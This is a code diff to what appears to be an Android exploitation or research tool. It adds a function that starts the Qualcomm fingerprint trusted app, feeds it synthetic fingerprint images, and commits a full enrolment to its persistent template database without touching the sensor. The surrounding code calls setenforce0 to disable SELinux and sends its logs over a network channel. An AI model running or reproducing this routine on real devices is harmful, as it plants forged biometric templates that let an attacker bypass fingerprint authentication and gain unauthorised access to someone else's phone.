@@ -63,6 +63,7 @@ static int g_fpc_inject;
 static int g_fpc_enrol;
 static int g_fpc_var;
 static int g_fpc_mt;
+static int g_fpc_end;
 static int g_net_fd = -1;
 static const char *g_seq;
 static const char *g_go_path = "/data/local/tmp/root_go";
@@ -3164,6 +3165,93 @@ out:
     close(ion);
 }
 
+/* Full sensor-free enrolment: begin -> repeated inject/enrol until
+ * remaining=0 -> end_enrol (0xb,2), then count/db id. end_enrol commits
+ * the wrapped template DB (persistent in the TA storage); reversible
+ * via delete/load_empty. Gated by --fpc-end. */
+static void fpc_end_probe(FILE *o)
+{
+    char ln[256];
+    int ion = open("/dev/ion", O_RDWR);
+    if (ion < 0) {
+        snprintf(ln, sizeof(ln), "== fend ion errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); return;
+    }
+    struct ion_alloc_q ad;
+    memset(&ad, 0, sizeof(ad));
+    ad.len = 0x3000; ad.align = 0x1000; ad.heap_mask = 0x8000000;
+    if (ioctl(ion, ION_IOC_ALLOC_, &ad) != 0) {
+        snprintf(ln, sizeof(ln), "== fend alloc errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(ion); return;
+    }
+    struct ion_fd_q fdq = { ad.handle, -1 };
+    if (ioctl(ion, ION_IOC_MAP_, &fdq) != 0) {
+        snprintf(ln, sizeof(ln), "== fend map errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(ion); return;
+    }
+    uint8_t *buf = mmap(NULL, 0x3000, PROT_READ | PROT_WRITE, MAP_SHARED, fdq.fd, 0);
+    if (buf == MAP_FAILED) {
+        snprintf(ln, sizeof(ln), "== fend mmap errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); close(fdq.fd); close(ion); return;
+    }
+    struct QSEECom_handle *h = NULL;
+    int sr = QSEECom_start_app(&h, "/firmware/image", "fpctzapp", 0x80);
+    snprintf(ln, sizeof(ln), "== fend start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr != 0 || !h) goto out;
+    {
+        uint8_t *base = *(uint8_t **)h;
+        uint32_t blen = *(uint32_t *)((char *)h + 8);
+        if (!base || blen < 0x80) goto out;
+        int rb = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 0, 0, NULL, 0);
+        uint32_t bst = ((uint32_t *)buf)[2];
+        snprintf(ln, sizeof(ln), "== fend begin rc=%d st=%08x\n", rb, bst);
+        fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        uint32_t rem = 0xffffffffu;
+        int done = 0;
+        for (int i = 0; i < 30; i++) {
+            uint8_t img[0x2a00];
+            fpc_mk_raster(1 + (i % 3), img);
+            int ri = fpc_send_pkt(h, base, buf, fdq.fd, 6, 4, 0x2a00, img, 0x2a00);
+            uint32_t ist = ((uint32_t *)buf)[2];
+            int re = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 1, 0, NULL, 0);
+            uint32_t est = ((uint32_t *)buf)[2];
+            rem = ((uint32_t *)buf)[3];
+            snprintf(ln, sizeof(ln), "== ftouch %d inj=%d:%08x enrol=%d:%08x rem=%08x\n",
+                     i, ri, ist, re, est, rem);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+            if (send_alarmed) break;
+            if (rem == 0 || est == 0) { done = 1; break; }
+        }
+        if (done || rem == 0) {
+            int rend = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 2, 0, NULL, 0);
+            uint32_t est = ((uint32_t *)buf)[2];
+            snprintf(ln, sizeof(ln), "== fend end_enrol rc=%d st=%08x\n", rend, est);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        } else {
+            snprintf(ln, sizeof(ln), "== fend NOT complete rem=%08x, no end_enrol\n", rem);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        }
+        {
+            int r8 = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 8, 5, NULL, 0);
+            uint32_t st8 = ((uint32_t *)buf)[2];
+            snprintf(ln, sizeof(ln), "== fend count rc=%d st=%08x cnt=%08x id0=%08x\n",
+                     r8, st8, ((uint32_t *)buf)[3], ((uint32_t *)buf)[4]);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+            int r11 = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 11, 0, NULL, 0);
+            uint32_t st = ((uint32_t *)buf)[2];
+            snprintf(ln, sizeof(ln), "== fend dbid rc=%d st=%08x id=%08x %08x\n",
+                     r11, st, ((uint32_t *)buf)[4], ((uint32_t *)buf)[5]);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        }
+    }
+out:
+    if (h) QSEECom_shutdown_app(&h);
+    munmap(buf, 0x3000);
+    close(fdq.fd);
+    close(ion);
+}
+
 /* Legacy keymaster v0 (cmd 1..4 -> handler 0x1745c). The handler takes
  * (u32@+4, u32@+8) as the physical address and length of a registered
  * buffer. The userspace lib attaches to the already-loaded keymaster app
@@ -3743,6 +3831,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--fpc-enrol")) g_fpc_enrol = 1;
         else if (!strcmp(argv[i], "--fpc-enrol-var")) g_fpc_var = 1;
         else if (!strcmp(argv[i], "--fpc-multitouch")) g_fpc_mt = 1;
+        else if (!strcmp(argv[i], "--fpc-end")) g_fpc_end = 1;
         else if (!strcmp(argv[i], "--tries") && i + 1 < argc) g_tries = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hog-mb") && i + 1 < argc) hog_mb = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--seq") && i + 1 < argc) g_seq = argv[++i];
@@ -3833,6 +3922,20 @@ int main(int argc, char **argv) {
     maybe_start_kmsg();
     if (g_km_inline || g_km_ion) ion_snapshot();
     setenforce0();
+
+    /* Full enrolment + end_enrol (commits the wrapped template DB). */
+    if (g_fpc_end) {
+        char fp[64];
+        snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_enr_%d.txt", getpid());
+        FILE *fo = fopen(fp, "w");
+        if (!fo) return 1;
+        setvbuf(fo, NULL, _IONBF, 0);
+        fprintf(fo, "== fpc-end uid=%d pid=%d\n", getuid(), getpid());
+        fpc_end_probe(fo);
+        fclose(fo);
+        sync();
+        return 0;
+    }
 
     /* Multi-touch enrolment: repeated inject/enrol, RAM-only. */
     if (g_fpc_mt) {
